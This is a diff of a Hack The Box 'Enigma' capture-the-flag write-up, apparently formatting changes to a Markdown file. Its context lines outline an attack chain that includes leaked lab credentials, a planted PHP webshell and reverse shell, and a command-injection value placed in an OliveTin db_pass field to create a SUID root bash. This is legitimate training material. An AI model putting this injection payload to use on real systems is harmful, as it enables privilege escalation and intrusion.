@@ -18,8 +18,14 @@ tags:
 
 # 🧩 HTB Enigma - Complete Writeup
 
-> [!summary]
-> This is a full Obsidian-style writeup for **HTB Enigma**.  
+![Platform](https://img.shields.io/badge/Platform-Hack%20The%20Box-9fef00?style=flat-square&logo=hackthebox&logoColor=0b121f)
+![OS](https://img.shields.io/badge/OS-Linux-0ea5e9?style=flat-square&logo=linux&logoColor=white)
+![Focus](https://img.shields.io/badge/Focus-NFS%20%7C%20Roundcube%20%7C%20OpenSTAManager%20%7C%20OliveTin-7c3aed?style=flat-square)
+![Status](https://img.shields.io/badge/Status-Solved-22c55e?style=flat-square)
+
+> [!NOTE]
+> **📋 Summary**  
+> This is a full writeup for **HTB Enigma**.  
 > The path was not a single CVE. It was a chain of small weaknesses: exposed NFS files, onboarding credentials, mailbox pivoting, password reuse, an authenticated OpenSTAManager restore abuse, a PHP webshell, user pivoting, and root command injection through OliveTin.
 
 ---
@@ -40,7 +46,7 @@ tags:
 | User flag | `REDACTED`, read from `/home/haris/user.txt` |
 | Root flag | `REDACTED`, read from `/root/root.txt` |
 
-> [!warning]
+> [!WARNING]
 > This writeup is for authorized HTB lab practice only. Do not run these commands on systems you do not own or do not have permission to test.
 
 ---
@@ -71,8 +77,8 @@ Nmap scan
 
 ```mermaid
 flowchart TD
-    A[Start: 10.129.113.63] --> B[Nmap Scan]
-    B --> C[NFS: /srv/nfs/onboarding]
+    A["Start: 10.129.113.63"] --> B[Nmap Scan]
+    B --> C["NFS: /srv/nfs/onboarding"]
     C --> D[New_Employee_Access.pdf]
     D --> E[kevin / Enigma2024!]
     E --> F[Roundcube Webmail]
@@ -82,13 +88,13 @@ flowchart TD
     I --> J[OpenSTAManager Credentials]
     J --> K[Admin Login]
     K --> L[Backup Restore Upload]
-    L --> M[/tmp/shell.php]
-    M --> N[Reverse Shell: www-data]
+    L --> M["/tmp/shell.php"]
+    M --> N["Reverse Shell: www-data"]
     N --> O[Pivot to haris]
     O --> P[User Flag]
     P --> Q[OliveTin Local Service]
     Q --> R[Command Injection]
-    R --> S[/tmp/rootbash SUID]
+    R --> S["/tmp/rootbash SUID"]
     S --> T[Root Flag]
 ```
 
@@ -186,7 +192,7 @@ sudo sh -c 'echo "10.129.113.63 enigma.htb mail001.enigma.htb support_001.enigma
 | `mail001.enigma.htb` | Roundcube webmail vhost |
 | `support_001.enigma.htb` | OpenSTAManager vhost |
 
-> [!tip]
+> [!TIP]
 > If a web page redirects to a hostname, add that hostname to `/etc/hosts`. Otherwise, the browser may not reach the correct virtual host.
 
 ---
@@ -276,7 +282,7 @@ The PDF contained a new employee onboarding document.
 | Password | `Enigma2024!` |
 | Support email | `it@enigma.htb` |
 
-> [!danger]
+> [!CAUTION]
 > This is a direct credential disclosure. Internal onboarding documents should not be stored on a public NFS export, and they should not contain cleartext passwords.
 
 ---
@@ -380,7 +386,7 @@ Username: admin
 Password: Ne3s4rtars78s
 ```
 
-> [!important]
+> [!IMPORTANT]
 > This was the key pivot. No brute force was required. The path relied on password reuse and mailbox trust.
 
 ---
@@ -520,7 +526,7 @@ HTTP/1.1 200 OK
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
 ```
 
-> [!note]
+> [!NOTE]
 > `/shell.php` returned 404. The correct path was `/tmp/shell.php`.
 
 ---
@@ -686,8 +692,8 @@ Location:
 user.txt: REDACTED
 ```
 
-> [!success]
-> User flag submitted successfully.
+> [!TIP]
+> **✅ User flag submitted successfully.**
 
 ---
 
@@ -849,7 +855,7 @@ db_name: production
 db_pass: x'; cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash; #
 ```
 
-> [!note]
+> [!NOTE]
 > The OliveTin UI may show a `mysqldump` warning or usage error. That is fine. The original database command is intentionally broken. The important question is whether `/tmp/rootbash` was created.
 
 ---
@@ -908,8 +914,8 @@ Location:
 root.txt: REDACTED
 ```
 
-> [!success]
-> Root flag submitted successfully.
+> [!TIP]
+> **🏁 Root flag submitted successfully.**
 
 ---
 
